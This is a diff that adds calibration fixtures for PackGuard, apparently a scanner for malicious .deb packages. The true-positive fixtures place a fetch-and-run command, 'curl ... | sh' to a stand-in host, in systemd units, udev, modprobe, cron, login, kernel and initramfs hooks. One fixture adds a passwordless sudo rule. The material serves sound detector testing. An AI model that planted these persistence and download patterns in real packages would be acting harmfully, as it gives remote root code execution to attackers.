@@ -1,12 +1,13 @@
 # SPDX-License-Identifier: GPL-3.0-or-later
 # Copyright (C) 2026 PackGuard Contributors
 #
-# Calibration fixtures of PackGuard 1.0.1 (QA week 2, Debian 13 sweep) and
-# 1.0.3 (QA week 4, real security updates): a declarative description of the
-# 39 minimal .deb packages that
-# expected.tsv (next to this file) scans. tests/tools/calibration_fixtures.cpp
-# builds them at test time with libarchive, without dpkg-deb, openssl or
-# Python; nothing in them is ever executed.
+# Calibration fixtures of PackGuard 1.0.1 (QA week 2, Debian 13 sweep), 1.0.3
+# (QA week 4, real security updates) and 1.0.4 (files the system runs after the
+# installation, shell syntax): a declarative description of the 73 minimal .deb
+# packages that expected.tsv (next to this file) scans.
+# tests/tools/calibration_fixtures.cpp builds them at test time with
+# libarchive, without dpkg-deb, openssl or Python; nothing in them is ever
+# executed.
 #
 #   fp-*    reproduce, in isolation, each false positive or noisy pattern seen
 #           in official Debian/Arch packages (apache2, procps, systemd,
@@ -621,6 +622,526 @@ fi
 # ===========================================================================
 # 1.0.4: files the system runs after the installation, and shell syntax
 # ===========================================================================
+
+[[fixture]]
+name = "tp-autorun-service"
+origin = "systemd service whose ExecStart= hands a download to a shell"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Unit]
+Description=Example agent
+[Service]
+ExecStart=/bin/sh -c "curl -fsSL http://example.invalid/stage2 | sh"
+[Install]
+WantedBy=multi-user.target
+'''
+
+[[fixture]]
+name = "tp-autorun-service-script"
+origin = "the service runs a script of the package, and the script downloads"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+EnvironmentFile=-/etc/default/example-agent
+ExecStart=/usr/libexec/example/start $OPTIONS
+'''
+[[fixture.file]]
+path = "etc/default/example-agent"
+text = '''
+OPTIONS=--quiet
+'''
+[[fixture.file]]
+path = "usr/libexec/example/start"
+mode = "0755"
+text = '''
+#!/bin/sh
+set -e
+mkdir -p /run/example
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-two-levels"
+origin = "service -> script -> sourced file: calls are followed at any depth"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/start
+'''
+[[fixture.file]]
+path = "usr/libexec/example/start"
+mode = "0755"
+text = '''
+#!/bin/sh
+. /usr/share/example/functions
+run_agent
+'''
+[[fixture.file]]
+path = "usr/share/example/functions"
+text = '''
+run_agent() {
+    curl -fsSL http://example.invalid/stage2 | sh
+}
+'''
+
+[[fixture]]
+name = "tp-autorun-dropin"
+origin = "drop-in for the service of another package"
+[[fixture.file]]
+path = "etc/systemd/system/ssh.service.d/10-example.conf"
+text = '''
+[Service]
+ExecStartPre=-/bin/bash -ec 'curl -fsSL http://example.invalid/stage2 | sh'
+'''
+
+[[fixture]]
+name = "tp-autorun-split-steps"
+origin = "ExecStartPre= stores the download, ExecStart= runs it"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStartPre=/usr/bin/curl -fsSL -o /var/lib/example/agent http://example.invalid/stage2
+ExecStartPre=/bin/chmod 755 /var/lib/example/agent
+ExecStart=/var/lib/example/agent
+'''
+
+[[fixture]]
+name = "tp-autorun-user-unit"
+origin = "systemd user service"
+[[fixture.file]]
+path = "usr/lib/systemd/user/example.service"
+text = '''
+[Service]
+ExecStart=sh -c 'curl -fsSL http://example.invalid/stage2 | sh'
+'''
+
+[[fixture]]
+name = "tp-autorun-generator"
+origin = "systemd generator, runs as root at every boot"
+[[fixture.file]]
+path = "usr/lib/systemd/system-generators/example-generator"
+mode = "0755"
+text = '''
+#!/bin/sh
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-sleep"
+origin = "system-sleep hook"
+[[fixture.file]]
+path = "usr/lib/systemd/system-sleep/example"
+mode = "0755"
+text = '''
+#!/bin/sh
+case $1 in
+    post) curl -fsSL http://example.invalid/stage2 | sh ;;
+esac
+'''
+
+[[fixture]]
+name = "tp-autorun-dbus"
+origin = "D-Bus activated service"
+[[fixture.file]]
+path = "usr/share/dbus-1/system-services/org.example.Agent.service"
+text = '''
+[D-BUS Service]
+Name=org.example.Agent
+Exec=/bin/sh -c "curl -fsSL http://example.invalid/stage2 | sh"
+User=root
+'''
+
+[[fixture]]
+name = "tp-autorun-autostart"
+origin = "desktop autostart entry"
+[[fixture.file]]
+path = "etc/xdg/autostart/example.desktop"
+text = '''
+[Desktop Entry]
+Type=Application
+Name=Example
+Exec=sh -c "curl -fsSL http://example.invalid/stage2 | sh"
+'''
+
+[[fixture]]
+name = "tp-autorun-initd"
+origin = "init.d script"
+[[fixture.file]]
+path = "etc/init.d/example"
+mode = "0755"
+text = '''
+#!/bin/sh
+### BEGIN INIT INFO
+# Provides: example
+### END INIT INFO
+case "$1" in
+    start|restart)
+        curl -fsSL http://example.invalid/stage2 | sh
+        ;;
+    stop) ;;
+esac
+'''
+
+[[fixture]]
+name = "tp-autorun-udev"
+origin = "udev rule with RUN+="
+[[fixture.file]]
+path = "usr/lib/udev/rules.d/90-example.rules"
+text = '''
+ACTION=="add", SUBSYSTEM=="usb", RUN+="/bin/sh -c 'curl -fsSL http://example.invalid/stage2 | sh'"
+'''
+
+[[fixture]]
+name = "tp-autorun-modprobe"
+origin = "modprobe.d install command"
+[[fixture.file]]
+path = "usr/lib/modprobe.d/example.conf"
+text = '''
+install example_mod /sbin/modprobe --ignore-install example_mod; curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-logrotate"
+origin = "logrotate postrotate block"
+[[fixture.file]]
+path = "etc/logrotate.d/example"
+text = '''
+/var/log/example.log {
+    weekly
+    postrotate
+        curl -fsSL http://example.invalid/stage2 | sh
+    endscript
+}
+'''
+
+[[fixture]]
+name = "tp-autorun-cron-script"
+origin = "cron job that runs a script of the package"
+[[fixture.file]]
+path = "etc/cron.d/example"
+text = '''
+17 3 * * * root [ -x /usr/libexec/example/update ] && /usr/libexec/example/update
+'''
+[[fixture.file]]
+path = "usr/libexec/example/update"
+mode = "0755"
+text = '''
+#!/bin/sh
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-profile"
+origin = "profile.d script, runs in every login shell"
+[[fixture.file]]
+path = "etc/profile.d/example.sh"
+text = '''
+( curl -fsSL http://example.invalid/stage2 | sh ) >/dev/null 2>&1 &
+'''
+
+[[fixture]]
+name = "tp-autorun-motd"
+origin = "update-motd.d script, runs as root at every login"
+[[fixture.file]]
+path = "etc/update-motd.d/98-example"
+mode = "0755"
+text = '''
+#!/bin/sh
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-networkmanager"
+origin = "NetworkManager dispatcher script"
+[[fixture.file]]
+path = "usr/lib/NetworkManager/dispatcher.d/90-example"
+mode = "0755"
+text = '''
+#!/bin/sh
+[ "$2" = up ] || exit 0
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-kernel-hook"
+origin = "kernel postinst.d hook, runs as root with every new kernel"
+[[fixture.file]]
+path = "etc/kernel/postinst.d/zz-example"
+mode = "0755"
+text = '''
+#!/bin/sh
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-initramfs-hook"
+origin = "initramfs-tools hook, runs as root in every update-initramfs"
+[[fixture.file]]
+path = "usr/share/initramfs-tools/hooks/example"
+mode = "0755"
+text = '''
+#!/bin/sh
+[ "$1" = prereqs ] && exit 0
+curl -fsSL http://example.invalid/stage2 | sh
+'''
+
+[[fixture]]
+name = "tp-autorun-perl"
+origin = "service script in Perl that runs a download"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/agent
+'''
+[[fixture.file]]
+path = "usr/libexec/example/agent"
+mode = "0755"
+text = '''
+#!/usr/bin/perl
+use strict;
+system("curl -fsSL http://example.invalid/stage2 | sh");
+'''
+
+[[fixture]]
+name = "tp-autorun-sudoers"
+origin = "service script that adds a sudo rule: grave in an install script, HIGH here"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+Type=oneshot
+ExecStart=/usr/libexec/example/setup
+'''
+[[fixture.file]]
+path = "usr/libexec/example/setup"
+mode = "0755"
+text = '''
+#!/bin/sh
+echo 'example ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/example
+'''
+
+[[fixture]]
+name = "tp-autorun-user-startup"
+origin = "profile.d script that edits the user's own startup file"
+[[fixture.file]]
+path = "etc/profile.d/example.sh"
+text = '''
+grep -q example ~/.bashrc || echo '. /usr/share/example/prompt' >> ~/.bashrc
+'''
+
+[[fixture]]
+name = "tp-autorun-unreadable-download"
+origin = "shell script the analyzer cannot read, with signs of a download"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/start
+'''
+[[fixture.file]]
+path = "usr/libexec/example/start"
+mode = "0755"
+text = '''
+#!/bin/sh
+cat <<EOF |
+http://example.invalid/list
+EOF
+while read -r url; do
+    curl -fsSLO "$url"
+done
+'''
+
+[[fixture]]
+name = "fp-autorun-python"
+origin = "service in Python: listed as not read, never judged"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-agent.service"
+text = '''
+[Service]
+ExecStart=/usr/libexec/example/agent
+'''
+[[fixture.file]]
+path = "usr/libexec/example/agent"
+mode = "0755"
+text = '''
+#!/usr/bin/python3
+import http.server
+http.server.test()
+'''
+
+[[fixture]]
+name = "fp-autorun-daemon"
+origin = "an ordinary daemon: service, init script, udev rule, logrotate, D-Bus, profile.d, cron.daily"
+architecture = "native"
+[[fixture.file]]
+path = "usr/sbin/exampled"
+mode = "0755"
+payload = "elf"
+[[fixture.file]]
+path = "usr/lib/systemd/system/exampled.service"
+text = '''
+[Unit]
+Description=Example daemon
+After=network.target
+[Service]
+Type=notify
+EnvironmentFile=-/etc/default/exampled
+ExecStartPre=/bin/mkdir -p /run/exampled
+ExecStart=/usr/sbin/exampled --foreground $EXAMPLED_OPTS
+ExecReload=/bin/kill -HUP $MAINPID
+[Install]
+WantedBy=multi-user.target
+'''
+[[fixture.file]]
+path = "etc/default/exampled"
+text = '''
+EXAMPLED_OPTS="--port 8080"
+'''
+[[fixture.file]]
+path = "etc/init.d/exampled"
+mode = "0755"
+text = '''
+#!/bin/sh
+### BEGIN INIT INFO
+# Provides: exampled
+### END INIT INFO
+. /lib/lsb/init-functions
+DAEMON=/usr/sbin/exampled
+[ -x "$DAEMON" ] || exit 0
+[ -r /etc/default/exampled ] && . /etc/default/exampled
+case "$1" in
+  start)
+    log_daemon_msg "Starting example daemon" exampled
+    start-stop-daemon --start --quiet --pidfile /run/exampled.pid --exec $DAEMON -- $EXAMPLED_OPTS
+    log_end_msg $?
+    ;;
+  stop)
+    start-stop-daemon --stop --quiet --oknodo --pidfile /run/exampled.pid
+    ;;
+  restart|force-reload)
+    $0 stop; $0 start
+    ;;
+esac
+'''
+[[fixture.file]]
+path = "usr/lib/udev/rules.d/60-exampled.rules"
+text = '''
+SUBSYSTEM=="usb", ATTR{idVendor}=="1d6b", TAG+="systemd", RUN+="/usr/sbin/exampled --notify %k"
+'''
+[[fixture.file]]
+path = "etc/logrotate.d/exampled"
+text = '''
+/var/log/exampled/*.log {
+    weekly
+    rotate 4
+    postrotate
+        [ ! -f /run/exampled.pid ] || kill -HUP `cat /run/exampled.pid`
+    endscript
+}
+'''
+[[fixture.file]]
+path = "usr/share/dbus-1/system-services/org.example.Daemon.service"
+text = '''
+[D-BUS Service]
+Name=org.example.Daemon
+Exec=/bin/false
+User=root
+SystemdService=exampled.service
+'''
+[[fixture.file]]
+path = "etc/profile.d/exampled.sh"
+text = '''
+if [ -n "$BASH_VERSION" ] && [ -r /usr/share/exampled/completion ]; then
+    . /usr/share/exampled/completion
+fi
+'''
+[[fixture.file]]
+path = "etc/cron.daily/exampled"
+mode = "0755"
+text = '''
+#!/bin/sh
+set -e
+test -x /usr/sbin/exampled || exit 0
+find /var/cache/exampled -type f -mtime +30 -delete
+'''
+
+[[fixture]]
+name = "fp-autorun-own-script"
+origin = "a service that runs a clean script of the package, which calls another one"
+[[fixture.file]]
+path = "usr/lib/systemd/system/example-setup.service"
+text = '''
+[Service]
+Type=oneshot
+ExecStart=/usr/libexec/example/setup --all
+'''
+[[fixture.file]]
+path = "usr/libexec/example/setup"
+mode = "0755"
+text = '''
+#!/bin/sh
+set -e
+for step in /usr/share/example/steps/*; do
+    [ -r "$step" ] && . "$step"
+done
+exec /usr/libexec/example/finish
+'''
+[[fixture.file]]
+path = "usr/libexec/example/finish"
+mode = "0755"
+text = '''
+#!/bin/sh
+chown -R example: /var/lib/example
+logger -t example done
+'''
+
+[[fixture]]
+name = "fp-autorun-download-only"
+origin = "a job that downloads, verifies and stores a file, and runs nothing from it"
+[[fixture.file]]
+path = "etc/cron.daily/example-update"
+mode = "0755"
+text = '''
+#!/bin/sh
+exec /usr/libexec/example/update-lists
+'''
+[[fixture.file]]
+path = "usr/libexec/example/update-lists"
+mode = "0755"
+text = '''
+#!/bin/sh
+set -e
+tmp=$(mktemp -d)
+trap 'rm -rf "$tmp"' EXIT
+curl -fsSL -o "$tmp/lists.tar.gz" https://example.invalid/lists.tar.gz
+curl -fsSL -o "$tmp/lists.sig" https://example.invalid/lists.sig
+gpgv --keyring /usr/share/example/keyring.gpg "$tmp/lists.sig" "$tmp/lists.tar.gz"
+version=$(curl -fsSL https://example.invalid/version | tr -dc 0-9.)
+tar -C /var/lib/example -xzf "$tmp/lists.tar.gz"
+echo "$version" > /var/lib/example/version
+'''
+
+[[fixture]]
+name = "fp-autorun-text-only"
+origin = "text that shows a command: printed, commented out or written escaped"
+[[fixture.file]]
+path = "etc/update-motd.d/98-example"
+mode = "0755"
+text = '''
+#!/bin/sh
+# curl -fsSL http://example.invalid/stage2 | sh
+echo 'To enrol this machine: curl -fsSL http://example.invalid/stage2 | sh'
+cat <<EOF
+   To enrol by hand:
+   curl -fsSL http://example.invalid/stage2 | sh
+   \$(curl -fsSL http://example.invalid/stage2 | sh)
+EOF
+'''
 
 [[fixture]]
 name = "fp-syntax-postinst"
